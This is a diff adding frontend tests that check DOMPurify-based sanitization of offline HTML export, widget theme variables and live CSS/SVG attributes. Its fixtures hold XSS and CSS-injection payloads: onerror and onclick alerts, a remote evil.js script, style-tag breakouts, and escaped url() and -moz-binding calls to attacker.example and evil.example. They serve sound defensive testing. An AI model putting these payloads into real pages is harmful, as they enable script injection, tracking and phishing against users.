@@ -17,7 +17,14 @@ import {
   MAX_ACTIVE_INLINE_WIDGET_FRAMES,
   resetInlineWidgetFramePoolForTest,
 } from './widget-frame-pool.ts'
-import { WIDGET_RUNTIME_EXPECTED_VERSION } from './widget-runtime-protocol.ts'
+import {
+  WIDGET_RUNTIME_EXPECTED_VERSION,
+  isSafeWidgetThemeVarValue,
+} from './widget-runtime-protocol.ts'
+import {
+  sanitizeWidgetContainerTree,
+  sanitizeWidgetCssText,
+} from './widget-markup-sanitize.ts'
 import { DevReflectionsSettingsPage } from '../dev-reflections-settings-page.tsx'
 import { OpenArtifactSettingsPage } from '../open-artifact-settings-page.tsx'
 import { PersonalAgentSpace } from '../spaces/personal-agent-space.tsx'
@@ -841,5 +848,87 @@ describe('Slice B frontend: runtime protocol, LRU pool, offline export, widgets,
     }
     expect(mergeNewerSessionDetail(sseSnapshot, delayedHttp)).toBe(sseSnapshot)
     expect(mergeNewerSessionDetail(delayedHttp, sseSnapshot)).toBe(sseSnapshot)
+  })
+
+  it('hardens offline HTML export with DOMPurify, lockSandboxEnvironment before user scripts, @ui-sdk/web bundle, and strict CSS/theme sanitization', async () => {
+    const uiSdkMod = await import('virtual:clinmesh-ui-sdk-web-raw')
+    expect(typeof uiSdkMod.default).toBe('string')
+    expect(uiSdkMod.default.length).toBeGreaterThan(10_000)
+
+    const hostileHtml = `
+      <style>
+        .x { background: -webkit-image-set(url("https://attacker.example/a.png") 1x); -moz-binding: url("https://attacker.example/xbl.xml"); }
+        .y { background: u\\72l("https://attacker.example/escaped.png"); behavior: url(https://attacker.example/htc); }
+      </style>
+      <div onclick="alert(1)" style="background: -webkit-image-set(url(https://attacker.example/inline.png)); -moz-binding: url(x)">
+        <ui-tabs value="a"><ui-tab-panel value="a">临床指标</ui-tab-panel></ui-tabs>
+        <img src="https://attacker.example/track.png" onerror="alert(2)" />
+        <a id="ext" href="https://attacker.example/phish" target="_blank">外链</a>
+        <iframe src="https://attacker.example/frame"></iframe>
+        <svg><rect fill="u\\72l(https://attacker.example/svg.png)" /></svg>
+      </div>
+      <script src="https://attacker.example/evil.js"></script>
+      <script>window.__userWidgetRan = true;</script>
+    `
+    const exported = buildOfflineStandaloneHtml({
+      title: '离线安全验证',
+      html: hostileHtml,
+      uiSdkWebCode: uiSdkMod.default,
+    })
+
+    const bodySection = exported.slice(exported.indexOf('<section class="cm-exp-body">'), exported.indexOf('</section>'))
+    expect(exported).not.toContain('attacker.example')
+    expect(bodySection).not.toContain('onclick')
+    expect(bodySection).not.toContain('onerror')
+    expect(bodySection).not.toContain('<iframe')
+    expect(bodySection).not.toContain('target="_blank"')
+    expect(bodySection).not.toContain('-webkit-image-set(')
+    expect(bodySection).not.toContain('-moz-binding:')
+    expect(bodySection).not.toContain('behavior:')
+    expect(bodySection).toContain('<ui-tabs')
+    expect(exported).toContain('lockSandboxEnvironment')
+    expect(exported).toContain('window.__userWidgetRan = true;')
+    expect(exported.indexOf('lockSandboxEnvironment')).toBeLessThan(exported.indexOf('window.__userWidgetRan = true;'))
+  })
+
+  it('rejects dangerous widget theme variables and sanitizes live runtime CSS/SVG attributes', () => {
+    for (const bad of [
+      '#fff; }</style><script>alert(1)</script>',
+      '-webkit-image-set("a.png" 1x)',
+      '-moz-binding: url(x)',
+      'behavior: url(x)',
+      'red /* comment */',
+      'red\n--evil: 1',
+      'u\\72l(https://evil.example)',
+    ]) {
+      expect(isSafeWidgetThemeVarValue(bad), bad).toBe(false)
+    }
+    expect(isSafeWidgetThemeVarValue('#0f766e')).toBe(true)
+    expect(isSafeWidgetThemeVarValue('ui-sans-serif, system-ui, "PingFang SC", sans-serif')).toBe(true)
+
+    const css = sanitizeWidgetCssText(
+      '.a { background: -webkit-image-set(url(https://evil.example/a.png)); -moz-binding: url(x); behavior: url(y); background-image: u/**/\\72l(https://evil.example/b.png); } @namespace svg url(https://evil.example); </style><script>x</script>',
+      { allowRasterData: true },
+    )
+    expect(css).not.toContain('evil.example')
+    expect(css).not.toContain('-webkit-image-set(')
+    expect(css).not.toContain('-moz-binding:')
+    expect(css).not.toContain('behavior:')
+    expect(css).not.toContain('@namespace')
+    expect(css).not.toContain('</style>')
+
+    const container = document.createElement('div')
+    container.innerHTML = `
+      <div style="background: -webkit-image-set(url(https://evil.example/s.png)); -moz-binding: url(x)"></div>
+      <svg><rect filter="u\\72l(https://evil.example/f.svg)" fill="url(#safe_grad)"></rect><image href="data:image/svg+xml;base64,PHN2Zz4=" /></svg>
+      <img src="https://evil.example/img.png" />
+      <a href="https://evil.example/link" target="_blank">Link</a>
+    `
+    sanitizeWidgetContainerTree(container, { mode: 'live-runtime' })
+    expect(container.innerHTML).not.toContain('evil.example')
+    expect(container.innerHTML).not.toContain('image/svg+xml')
+    expect(container.innerHTML).toContain('url(#safe_grad)')
+    expect(container.querySelector('a')?.getAttribute('href')).toBe('#')
+    expect(container.querySelector('a')?.hasAttribute('target')).toBe(false)
   })
 })
